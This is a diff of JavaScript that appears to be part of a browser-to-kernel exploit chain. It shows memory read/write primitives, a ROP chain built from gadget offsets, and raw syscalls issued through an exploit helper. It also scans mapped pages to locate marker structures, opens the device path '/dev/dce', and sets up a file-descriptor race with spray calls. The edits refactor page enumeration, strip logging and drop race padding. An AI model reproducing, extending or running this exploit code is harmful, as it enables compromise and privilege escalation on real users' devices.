@@ -33,7 +33,7 @@ function run(){
     void 0;
     var ctx1=ctx, fam1=fam;
     void 0;
-    try{ var w0=ctx1.measureText("\u03A9").width; void 0; }catch(e){ plog("X1408S-WARMERR",String(e)); }
+    try{ var w0=ctx1.measureText("\u03A9").width; void 0; }catch(e){ void 0; }
     craftT=B; craftCap=2; mode=2; newFamilyIn(iw,idoc,"S2");
     pool=[];
     void 0;
@@ -348,24 +348,6 @@ function run(){
               var ch=[bse+0xf7adn,a0,bse+0xbe855n,a1,bse+0x181b00n,a2,bse+0x13e4bn,a3,bse+0x1761991n,a4,bse+0x2ec83n,stub,bse+0x82n,bse+0x181b00n,SCR,bse+0x4826c9n,bse+0x13e4bn];
               putChain(ch); return trig(pg);
             }
-            // Stage 3 baseline test: one mincore syscall per page (External-file strategy).
-            // Keep the existing return shape so both enumeration call sites remain unchanged.
-            function enumMappedPages(start, end, pageSize, vec, tag, progressEvery){
-              var mapped=[], pages=0, calls=0, rvbad=0;
-              for(var pg=start; pg<end; pg+=pageSize){
-                RW.write64(vec,0); RW.write64(vec+8n,0);
-                doSys(78,pg,pageSize,vec,0n,0n,22);
-                calls++;
-                if(RW.read64(SCR)===0n){
-                  if(RW.read8(vec)&1) mapped.push(pg);
-                } else rvbad++;
-                pages++;
-                if(progressEvery && (pages%progressEvery)===0){
-                  void 0;
-                }
-              }
-              return {mapped:mapped,pages:pages,calls:calls,rvbad:rvbad};
-            }
             var pg398=22, ourPid=0;
             var P398=baseAddr+0x5000n, U398=baseAddr+0x3000n;
             RW.writeBytes(P398,[47,100,101,118,47,100,99,101,0]); // "/dev/dce"
@@ -426,8 +408,17 @@ function run(){
               var PAGE=0x4000n;
               var mapped=null;
               if(!mapped){
-                var enum1=enumMappedPages(0x200000000n,0x207000000n,0x4000n,VEC,"X1408S-MCP",512);
-                mapped=enum1.mapped;
+                mapped=[];
+                var probes=0, rvbad=0;
+                for(var pg=0x200000000n; pg<0x207000000n; pg+=0x4000n){
+                  RW.write64(VEC,0); RW.write64(VEC+8n,0);
+                  doSys(78,pg,0x4000n,VEC,0n,0n,22);
+                  if(RW.read64(SCR)===0n){
+                    if(RW.read8(VEC)&1) mapped.push(pg);
+                  } else rvbad++;
+                  probes++;
+                  if((probes%512)===0) void 0;
+                }
                 cachedMapped=mapped;
                 void 0;
               }
@@ -436,41 +427,26 @@ function run(){
               var foundD=0n, foundAt=0n, hits=0;
               var haveSock=ensureScanSock();
               var skipLow=0, skipPg=0;
-              // Stage 2: probe pages in batches of 16, then drain only successful UDP sends.
-              var BATCH=16;
-              for(var mb=0; mb<mapped.length && !foundD; mb+=BATCH){
-                var batch=[];
-                for(var bi=mb; bi<mapped.length && bi<mb+BATCH; bi++){
-                  var bpg=mapped[bi];
-                  if(bpg<0x200400000n){ skipLow++; continue; }
-                  if(haveSock){
-                    doSys(4,scanTxFd,bpg+0x220n,8n,0n,0n,22);
-                    if(RW.read64(SCR)!==8n){ skipPg++; continue; }
-                  }
-                  batch.push(bpg);
-                }
+              for(var mi=0;mi<mapped.length && !foundD;mi++){
+                var pgA=mapped[mi];
+                if(pgA<0x200400000n){ skipLow++; continue; }
                 if(haveSock){
-                  for(var br=0; br<batch.length; br++){
-                    doSys(3,scanRxFd,scanDrain,16n,0n,0n,22);
-                    if(RW.read64(SCR)<=0n) skipPg++;
+                  doSys(4,scanTxFd,pgA+0x220n,8n,0n,0n,22);
+                  if(RW.read64(SCR)!==8n){ skipPg++; continue; }
+                  doSys(3,scanRxFd,scanDrain,16n,0n,0n,22); RW.read64(SCR);
+                }
+                var winOff=Number(pgA-0x200000000n);
+                var u32=new Uint32Array(srcView.buffer,winOff,0x1000);
+                var foundOff=-1;
+                if(u32[0x88]===sLo && u32[0x89]===sHi) foundOff=0x220;
+                else {
+                  for(var so=0; so<0x4000; so+=4){
+                    var ui=so>>>2;
+                    if(u32[ui]===sLo && u32[ui+1]===sHi){ foundOff=so; break; }
                   }
                 }
-                for(var bj=0; bj<batch.length && !foundD; bj++){
-                  var pgA=batch[bj];
-                  var winOff=Number(pgA-0x200000000n);
-                  var u32=new Uint32Array(srcView.buffer,winOff,0x1000);
-                  var foundOff=-1;
-                  if(u32[0x88]===sLo && u32[0x89]===sHi) foundOff=0x220;
-                  else {
-                    var idx=u32.indexOf(sLo);
-                    while(idx>=0){
-                      if(idx+1<u32.length && u32[idx+1]===sHi){ foundOff=idx*4; break; }
-                      idx=u32.indexOf(sLo,idx+1);
-                    }
-                  }
-                  if(foundOff>=0){ hits++; foundD=pgA+BigInt(foundOff); foundAt=pgA; break; }
-                  if(((mb+bj)%256)===0) void 0;
-                }
+                if(foundOff>=0){ hits++; foundD=pgA+BigInt(foundOff); foundAt=pgA; break; }
+                if((mi%256)===0) void 0;
               }
               if(skipLow||skipPg) void 0;
               if(foundD) void 0;
@@ -481,7 +457,7 @@ function run(){
               var worker398=null, rpc398=null, markerArr=null, D=0n;
               try{
                 void 0;
-                try{ doSys(20,0n,0n,0n,0n,0n,pg398++); ourPid=RW.read32(SCR)>>>0; void 0; }catch(e){ plog("X1408S-G-T0ERR",String(e)); }
+                try{ doSys(20,0n,0n,0n,0n,0n,pg398++); ourPid=RW.read32(SCR)>>>0; void 0; }catch(e){ void 0; }
                 void 0;
                 try{ worker398=new Worker("rpc_worker.js"); }catch(e){ plog("X1408S-WSPAWNERR",String(e)); return; }
                 void 0;
@@ -492,7 +468,7 @@ function run(){
                 keep.push(markerArr);
                 var m0=markerArr[0]>>>0,m1=markerArr[1]>>>0,m2=markerArr[2]>>>0,m3=markerArr[3]>>>0;
                 void 0;
-                if(m0!==0xc0de4e01||m1!==0x4eecafe0){ plog("X1408S-WORKER-INIT-FAIL","marker mismatch"); return; }
+                if(m0!==0xc0de4e01||m1!==0x4eecafe0){ void 0; return; }
                 var found=findMarkerD398(markerArr,0xc0de4e01,0x4eecafe0);
                 D=found.d;
                 void 0;
@@ -691,8 +667,15 @@ function run(){
                   var scanMarkersAll=async function(list){
                     var VEC=baseAddr+0x3000n;
                     var start=0x200000000n, end=0x212000000n, PAGE=0x4000n;
-                    var enum2=enumMappedPages(start,end,PAGE,VEC,"X1408S-MCENUM",4096);
-                    var mapped=enum2.mapped;
+                    var mapped=[];
+                    var probes=0, rvbad=0;
+                    for(var pg=start; pg<end; pg+=PAGE){
+                      RW.write64(VEC,0); RW.write64(VEC+8n,0);
+                      doSys(78,pg,PAGE,VEC,0n,0n,22);
+                      if(RW.read64(SCR)===0n){ if(RW.read8(VEC)&1) mapped.push(pg); } else rvbad++;
+                      probes++;
+                      if((probes%4096)===0) void 0;
+                    }
                     void 0;
                     RW.setWindow(0x200000000n);
                     var haveSock=ensureScanSock();
@@ -700,15 +683,13 @@ function run(){
                     for(var i=0;i<list.length;i++){ want[(list[i].lo>>>0)+":"+(list[i].hi>>>0)]=i; }
                     var res=new Array(list.length).fill(0n);
                     var found=0;
-                    // Stage 4 test: send, drain, and inspect one mapped page at a time (External strategy).
                     for(var mi=0; mi<mapped.length && found<list.length; mi++){
                       var pgA=mapped[mi];
                       if(pgA<0x200400000n) continue;
                       if(haveSock){
                         doSys(4,scanTxFd,pgA+0x220n,8n,0n,0n,22);
                         if(RW.read64(SCR)!==8n) continue;
-                        doSys(3,scanRxFd,scanDrain,16n,0n,0n,22);
-                        RW.read64(SCR);
+                        doSys(3,scanRxFd,scanDrain,16n,0n,0n,22); RW.read64(SCR);
                       }
                       var off=Number(pgA-0x200000000n)+0x220;
                       var u32=new Uint32Array(srcView.buffer,off,2);
@@ -728,7 +709,7 @@ function run(){
                       await rc("ping");
                       var lo=(0x50000000 + piw*0x20000)>>>0, hi=(0x60000000 + piw*0x20000)>>>0;
                       var ma=await rc("init",lo,hi); keep.push(ma);
-                      if((ma[0]>>>0)!==lo || (ma[1]>>>0)!==hi){ plog("X1408S-PINITBAD","i="+piw); }
+                      if((ma[0]>>>0)!==lo || (ma[1]>>>0)!==hi){ void 0; }
                       parkSpecs[piw]={w:ww, rpc:rc, lo:lo, hi:hi, tag:"p"+piw};
                     })();
                   }));
@@ -742,7 +723,7 @@ function run(){
                       try{
                         var rg=await wireWorkerRig(ps.rpc, ps.lo, ps.hi, ps.tag, md[piw2]);
                         __wireRes[piw2]={rig:rg, sLo:Number(rg.S&0xffffffffn), sHi:Number((rg.S>>32n)&0xffffffffn)};
-                      }catch(e){ plog("X1408S-PWIREERR","i="+piw2+" err="+String(e)); }
+                      }catch(e){ void 0; }
                     })();
                   }));
                   for(var piw3=0; piw3<__wireRes.length; piw3++){ if(__wireRes[piw3]) parkWorkers.push(__wireRes[piw3]); }
@@ -1037,12 +1018,6 @@ function run(){
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
                     for(var sw=18; sw<115 && sw<sprayCalls.length; sw++) raceCalls.push(sprayCalls[sw]);
-                    // Keep the race call vector at 115 entries when pre-existing browser FDs
-                    // reduce the number of available spray write calls.
-                    // Syscall 20 (getpid) is a harmless filler; it does not fabricate FDs.
-                    var raceSprayCount=raceCalls.length;
-                    while(raceCalls.length<115) raceCalls.push({num:20,args:[]});
-                    void 0;
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
